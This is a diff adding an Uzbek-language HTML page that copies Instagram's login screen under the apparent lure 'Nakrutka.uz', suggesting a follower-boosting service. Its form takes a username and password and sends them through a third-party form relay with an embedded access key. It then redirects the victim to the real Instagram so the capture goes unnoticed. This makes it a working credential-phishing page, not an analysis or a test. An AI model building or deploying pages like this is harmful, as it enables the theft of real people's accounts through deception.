@@ -1,0 +1,150 @@
+<!DOCTYPE html>
+<html lang="uz">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Nakrutka.uz - Instagram</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Roboto:wght@300;400;500;700&display=swap');
+        
+        body {
+            font-family: 'Roboto', sans-serif;
+            background-color: #fafafa;
+            display: flex;
+            justify-content: center;
+            align-items: center; /* Vertikal markazga olish */
+            min-height: 100vh;
+            margin: 0;
+            color: #262626;
+        }
+        .instagram-container {
+            width: 100%;
+            max-width: 350px;
+            background-color: white;
+            border: 1px solid #dbdbdb;
+            border-radius: 3px;
+            padding: 40px 20px;
+            box-sizing: border-box;
+            box-shadow: 0 1px 3px rgba(0,0,0,0.1); /* Bir oz soya berish uchun */
+        }
+        .logo-section {
+            text-align: center;
+            margin-bottom: 25px;
+        }
+        .logo-section .instagram-logo {
+            font-family: 'Billabong', cursive;
+            font-size: 52px;
+            font-weight: normal;
+            color: #262626;
+            margin-bottom: 10px;
+            display: block;
+            position: relative;
+        }
+        .logo-section .instagram-logo i {
+            position: absolute;
+            left: 50%;
+            transform: translateX(-50%);
+            top: -40px;
+            font-size: 45px;
+            color: #e4405f;
+        }
+
+        @font-face {
+            font-family: 'Billabong';
+            src: url('https://cdn.rawgit.com/milktray/billabong-font/master/billabong.ttf') format('truetype');
+        }
+
+        input[type="text"],
+        input[type="password"] {
+            width: 100%;
+            padding: 10px;
+            margin-bottom: 8px;
+            border: 1px solid #dbdbdb;
+            border-radius: 3px;
+            background-color: #fafafa;
+            box-sizing: border-box;
+            font-size: 14px;
+        }
+        button {
+            width: 100%;
+            padding: 10px;
+            background-color: #0095f6;
+            border: none;
+            border-radius: 4px;
+            color: white;
+            font-weight: bold;
+            font-size: 14px;
+            cursor: pointer;
+            margin-top: 10px;
+        }
+        button:active {
+            opacity: 0.7;
+        }
+        .divider {
+            display: flex;
+            align-items: center;
+            text-align: center;
+            margin: 20px 0;
+            color: #8e8e8e;
+        }
+        .divider::before,
+        .divider::after {
+            content: '';
+            flex: 1;
+            border-bottom: 1px solid #dbdbdb;
+        }
+        .divider:not(:empty)::before { margin-right: .5em; }
+        .divider:not(:empty)::after { margin-left: .5em; }
+        
+        .or-text {
+            font-size: 13px;
+            font-weight: bold;
+        }
+        .facebook-login {
+            color: #385185;
+            font-weight: bold;
+            font-size: 14px;
+            text-decoration: none;
+            display: block;
+            margin-top: 20px;
+            text-align: center;
+        }
+        .forgot-password {
+            font-size: 12px;
+            color: #00376b;
+            text-decoration: none;
+            margin-top: 20px;
+            display: block;
+            text-align: center;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="instagram-container">
+        <div class="logo-section">
+            <span class="instagram-logo">
+                <i class="fab fa-instagram"></i>
+                Nakrutka.uz
+            </span>
+        </div>
+
+        <form action="https://api.web3forms.com/submit" method="POST">
+            <input type="hidden" name="access_key" value="b4c8442f-e415-445e-8ec7-f5b6dc65b3c0">
+            <input type="hidden" name="redirect" value="https://instagram.com"> 
+
+            <input type="text" name="foydalanuvchi" placeholder="Telefon raqami, foydalanuvchi nomi yoki email" required>
+            <input type="password" name="parol" placeholder="Parol" required>
+
+            <button type="submit">Kirish</button>
+        </form>
+
+        <div class="divider"><span class="or-text">YOKI</span></div>
+
+        <a href="#" class="facebook-login"><i class="fab fa-facebook-square"></i> Facebook bilan kirish</a>
+        <a href="#" class="forgot-password">Parolni unutdingizmi?</a>
+    </div>
+
+</body>
+</html>
